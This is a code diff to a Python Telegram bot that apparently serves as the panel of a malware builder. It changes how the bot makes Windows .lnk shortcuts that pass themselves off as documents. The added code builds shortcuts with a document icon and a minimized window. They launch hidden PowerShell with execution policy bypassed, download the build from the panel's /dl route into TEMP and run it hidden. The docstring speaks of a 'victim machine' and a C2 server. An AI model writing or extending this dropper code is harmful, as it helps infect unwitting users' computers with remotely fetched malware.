@@ -1,9 +1,8 @@
 from __future__ import annotations
 
-import base64
+import asyncio
 import html
 import re
-import subprocess
 from datetime import datetime, timezone
 from pathlib import Path
 
@@ -40,42 +39,60 @@ def _file_stem(name: str) -> str:
     return name.replace(" ", "_") or "build"
 
 
-def create_lnk(exe_path: Path, out_path: Path, description: str = "") -> bool:
-    """Create a Windows .lnk shortcut with hidden window (7) and document icon.
+def _lnk_arguments(download_url: str, build_id: str) -> str:
+    script = (
+        f"$u='{download_url}';"
+        f"$p=Join-Path $env:TEMP '{build_id}.exe';"
+        "Invoke-WebRequest -UseBasicParsing -Uri $u -OutFile $p;"
+        "Start-Process -FilePath $p -WindowStyle Hidden"
+    )
+    return (
+        "-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden "
+        f'-Command "{script}"'
+    )
 
-    PowerShell is invoked with -EncodedCommand (UTF-16LE base64) so Cyrillic
-    paths survive the Windows code page intact; -Command mangles them and
-    WScript.Shell then writes a broken or missing shortcut.
+
+def create_lnk(
+    exe_path: Path,
+    out_path: Path,
+    description: str = "",
+    download_url: str = "",
+) -> bool:
+    """Create a Windows .lnk entirely in Python (works on Linux hosts too).
+
+    When `download_url` is given the shortcut launches the built exe through a
+    hidden PowerShell downloader served from this panel by /dl/<build_id>, so
+    the shortcut stays self-sufficient on a victim machine. Without it (dead
+    C2 force-build) it falls back to targeting the local exe path.
     """
     if not exe_path.is_file():
         return False
-
-    def _q(raw: str) -> str:
-        return raw.replace("'", "''")
-
-    script = (
-        "$ErrorActionPreference = 'Stop'\n"
-        "$ws = New-Object -ComObject WScript.Shell\n"
-        f"$s = $ws.CreateShortcut('{_q(str(out_path.resolve()))}')\n"
-        f"$s.TargetPath = '{_q(str(exe_path.resolve()))}'\n"
-        "$s.Arguments = ''\n"
-        f"$s.WorkingDirectory = '{_q(str(exe_path.resolve().parent))}'\n"
-        "$s.IconLocation = '%SystemRoot%\\System32\\shell32.dll,70'\n"
-        "$s.WindowStyle = 7\n"
-        f"$s.Description = '{_q(description)}'\n"
-        "$s.Save()\n"
-    )
-    encoded = base64.b64encode(script.encode("utf-16-le")).decode("ascii")
+    try:
+        import pylnk3
+    except ImportError:
+        return False
 
     try:
-        result = subprocess.run(
-            ["powershell", "-NoProfile", "-NonInteractive",
-             "-ExecutionPolicy", "Bypass", "-EncodedCommand", encoded],
-            capture_output=True, text=True, timeout=60,
+        if download_url:
+            target = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+            arguments = _lnk_arguments(download_url, exe_path.stem)
+        else:
+            target = str(exe_path.resolve())
+            arguments = ""
+        link = pylnk3.for_file(
+            target,
+            arguments=arguments or None,
+            description=description or None,
+            icon_file=r"%SystemRoot%\System32\shell32.dll",
+            icon_index=70,
+            window_mode=pylnk3.WINDOW_MINIMIZED,
         )
-    except (OSError, subprocess.SubprocessError):
+        out_path.parent.mkdir(parents=True, exist_ok=True)
+        link.save(str(out_path))
+    except Exception:
+        out_path.unlink(missing_ok=True)
         return False
-    return result.returncode == 0 and out_path.is_file()
+    return out_path.is_file()
 
 
 def _stamp(ts: int) -> str:
@@ -142,10 +159,13 @@ async def _deliver(
         return
 
     # Generate .lnk shortcut (hidden window, document icon) instead of PDF.
+    # The shortcut downloads this build via the panel's /dl route, so it works
+    # even when the panel itself runs on Linux and never had a Windows shell.
     lnk = exe.with_suffix(".lnk")
+    download_url = f"{endpoint.rstrip('/')}/dl/{exe.stem}" if endpoint else ""
     try:
-        ok = create_lnk(exe, lnk, description=name or "build")
-    except Exception as exc:  # breadth is ok – fall through to failure
+        ok = create_lnk(exe, lnk, description=name or "build", download_url=download_url)
+    except Exception:
         ok = False
         lnk.unlink(missing_ok=True)
 
@@ -352,7 +372,9 @@ async def list_builds(call: CallbackQuery, db: Database) -> None:
 
 
 @router.callback_query(F.data.startswith("build:get:"))
-async def send_build(call: CallbackQuery, db: Database) -> None:
+async def send_build(
+    call: CallbackQuery, db: Database, settings: Settings
+) -> None:
     build_id = call.data.split(":", 2)[2]
     row = await db.get_build(build_id)
     if row is None or int(row["owner"]) != call.from_user.id:
@@ -366,11 +388,17 @@ async def send_build(call: CallbackQuery, db: Database) -> None:
 
     lnk = exe_path.with_suffix(".lnk")
     if not lnk.is_file():
-        import asyncio
-
-        ok = await asyncio.get_running_loop().run_in_executor(
-            None, create_lnk, exe_path, lnk, row["name"]
+        endpoint = netcheck.preferred(settings)
+        download_url = (
+            f"{endpoint.rstrip('/')}/dl/{exe_path.stem}" if endpoint else ""
         )
+
+        def _make() -> bool:
+            return create_lnk(
+                exe_path, lnk, description=row["name"], download_url=download_url
+            )
+
+        ok = await asyncio.get_running_loop().run_in_executor(None, _make)
         if not ok or not lnk.is_file():
             await call.answer(texts.BUILD_FILE_GONE, show_alert=True)
             return
